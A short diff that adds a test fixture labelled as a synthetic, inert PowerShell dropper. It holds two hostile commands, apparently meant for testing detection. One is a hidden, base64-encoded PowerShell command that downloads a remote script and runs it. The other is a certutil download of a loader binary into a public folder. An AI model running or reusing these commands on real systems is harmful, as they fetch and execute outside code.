@@ -1,0 +1,3 @@
+# Synthetic inert PowerShell dropper test fixture
+powershell.exe -WindowStyle Hidden -EncodedCommand SQBuAHYAbwBrAGUALQBFAHgAcAByAGUAcwBzAGkAbwBuACAAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwAHMAOgAvAC8AZAByAG8AcAAtAHMAdABhAGcAZQAuAHgAeQB6AC8AbQBvAGQAdQBsAGUALgBwAHMAMQAnACkA
+certutil -urlcache -split -f http://192.0.2.55/loader.bin C:\Users\Public\loader.bin
